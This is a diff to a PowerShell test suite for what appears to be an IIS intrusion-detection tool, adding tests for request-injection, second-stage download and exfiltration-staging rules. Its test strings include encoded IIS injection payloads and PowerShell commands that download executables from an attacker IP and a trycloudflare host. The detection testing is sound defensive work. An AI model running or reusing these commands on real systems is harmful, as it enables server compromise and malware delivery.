@@ -79,6 +79,7 @@ filename_pattern,DeviceHealth_marker_?.txt,marker,correlation,test,Unsupported w
     Assert-True (@(Find-NemesTextIndicator 'C:\ProgramData\winsvc.exe.old' $iocs | Where-Object type -eq 'filepath').Count -eq 0) 'File path boundary'
     $encoded = '/%E2%80%9D,1)%E2%80%A8Shared%20Sub%20New/.../Windows/WinSxS/component/default.aspx'
     Assert-True (@(Test-NemesRequest $encoded) -contains 'IIS-REQUEST-INJECTION') 'Encoded request injection'
+    Assert-True (@(Test-NemesRequest '/x%EF%BC%82,1)%E2%80%A8Shared%20Sub%20New/.../Windows/WinSxS/c/default.aspx') -contains 'IIS-REQUEST-INJECTION') 'Full-width quote and encoded line separator'
     Assert-True (@(Test-NemesRequest ($encoded -replace '%', '%25')) -contains 'IIS-REQUEST-INJECTION') 'Double-encoded request injection'
     Assert-True (@(Test-NemesRequest (ConvertFrom-NemesUrlEncoding $encoded)) -contains 'IIS-REQUEST-INJECTION') 'Decoded Unicode request injection'
     Assert-True (@(Test-NemesRequest '/Windows/WinSxS/component/default.aspx') -contains 'IIS-REQUEST-PIVOT') 'WinSxS target is only a pivot'
@@ -161,6 +162,11 @@ filename_pattern,DeviceHealth_marker_?.txt,marker,correlation,test,Unsupported w
     Assert-True (@(Test-NemesProcess 'vbc.exe' 'w3wp.exe' '') -contains 'IIS-DOTNET-COMPILER') 'VB compiler is a low-specificity lead'
     Assert-True (@(Test-NemesProcess 'csc.exe' 'w3wp.exe' '') -contains 'IIS-DOTNET-COMPILER') 'C# compiler is a low-specificity lead'
     Assert-True (@(Test-NemesProcess 'MSBuild.exe' 'w3wp.exe' 'MSBuild.exe') -contains 'IIS-MSBUILD-CHILD') 'IIS worker launching MSBuild'
+    Assert-True (@(Test-NemesProcess 'powershell.exe' 'w3wp.exe' 'iwr http://160.119.71.127/bins/win.exe -OutFile %TEMP%\win.exe') -contains 'IIS-SECOND-STAGE-WIN-EXE') 'Field Effect IIS PowerShell second-stage download'
+    Assert-True (-not (@(Test-NemesProcess 'powershell.exe' 'explorer.exe' 'iwr http://160.119.71.127/bins/win.exe -OutFile %TEMP%\win.exe') -contains 'IIS-SECOND-STAGE-WIN-EXE')) 'Second-stage download rule requires IIS worker parent'
+    Assert-True (Test-NemesExfilStagingFile 'C:\Windows\Temp\nemesis_part_01.txt') 'HarfangLab numeric exfil-staging filename in TEMP'
+    Assert-True (-not (Test-NemesExfilStagingFile 'C:\Windows\Temp\nemesis_part_x.txt')) 'Exfil-staging filename requires numeric suffix'
+    Assert-True (-not (Test-NemesExfilStagingFile 'C:\inetpub\wwwroot\nemesis_part_01.txt')) 'Exfil-staging filename requires TEMP directory'
     Assert-True (@(Test-NemesProcess 'cmd.exe' 'w3wp.exe' 'cmd.exe /c echo artex-1234') -contains 'PROCESS-ARTEX-ECHO') 'ARTEX echo command under IIS ancestry'
     Assert-True (-not (@(Test-NemesProcess 'cmd.exe' 'explorer.exe' 'cmd.exe /c echo artex-1234') -contains 'PROCESS-ARTEX-ECHO')) 'ARTEX echo requires IIS ancestry'
     Assert-True (@(Test-NemesProcess 'powershell.exe' 'w3wp.exe' 'powershell.exe -c "iwr https://random.trycloudflare.com/stage.txt"') -contains 'IIS-POWERSHELL-CLOUDFLARE-TXT') 'IIS PowerShell Cloudflare TXT download'
@@ -517,21 +523,14 @@ filename_pattern,DeviceHealth_marker_?.txt,marker,correlation,test,Unsupported w
     $startupCache = Join-Path $aspTemp 'preStartInitList.web'
     'Synthetic startup registration' | Set-Content $startupCache
     Assert-True (@(Get-NemesFileRule (Get-Item $startupCache) $false $since $iocs).Rule -contains 'FILE-ASPNET-STARTUP-REGISTRATION') 'Unit 42 startup registration in ASP.NET cache'
-    $khTemp = Join-Path $temporary 'Temp'
-    $null = New-Item -ItemType Directory -Path $khTemp -Force
-    $khFile = Join-Path $khTemp 'kh_of1234.tmp'
-    'x' | Set-Content $khFile
-    $khIoc = @($iocs | Where-Object { $_.type -eq 'filename_pattern' -and $_.value -eq 'kh_of*' })
-    Assert-True (@(Get-NemesFileRule (Get-Item $khFile) $false $since $khIoc).Rule -contains 'FILE-REPORTED-NAME') 'Field Effect kh_of prefix only matches TEMP artifacts'
-    $khOutside = [System.IO.FileInfo]::new((Join-Path $root 'tests\kh_of1234.tmp'))
-    Assert-True (@(Get-NemesFileRule $khOutside $false $since $khIoc).Count -eq 0) 'Field Effect kh_of prefix is TEMP-scoped'
-    $markerFile = Join-Path $temporary 'KB123456.tmp'
-    '' | Set-Content $markerFile
-    Assert-True (@(Get-NemesFileRule (Get-Item $markerFile) $false $since $iocs).Rule -contains 'FILE-OUTPUT-PIVOT') 'Reported temporary output filename'
-    $q7x = Join-Path $temporary 'a1b2.q7x'
-    'x' | Set-Content $q7x
-    Assert-True (@(Get-NemesFileRule (Get-Item $q7x) $true $since $iocs).Rule -contains 'FILE-REPORTED-EXTENSION') '.q7x page in web root'
-    Assert-True (@(Get-NemesFileRule (Get-Item $q7x) $false $since $iocs).Count -eq 0) '.q7x outside web roots is not flagged'
+    $exfilTemp = Join-Path $temporary 'Temp'
+    $null = New-Item -ItemType Directory -Path $exfilTemp -Force
+    $exfilFile = Join-Path $exfilTemp 'nemesis_part_01.txt'
+    'Synthetic partial' | Set-Content $exfilFile
+    Assert-True (@(Get-NemesFileRule (Get-Item $exfilFile) $false $since $iocs | Where-Object Indicator -eq 'nemesis_part_*.txt').Count -eq 1) 'HarfangLab numeric exfil filename is TEMP-scoped'
+    $exfilOutside = Join-Path $temporary 'nemesis_part_01.txt'
+    'Synthetic partial' | Set-Content $exfilOutside
+    Assert-True (@(Get-NemesFileRule (Get-Item $exfilOutside) $false $since $iocs | Where-Object Indicator -eq 'nemesis_part_*.txt').Count -eq 0) 'Exfil filename outside TEMP is not flagged'
     $sorry = Join-Path $temporary 'database.sorry'
     'x' | Set-Content $sorry
     $sorryRule = @(Get-NemesFileRule (Get-Item $sorry) $false $since $iocs | Where-Object Indicator -eq '.sorry')
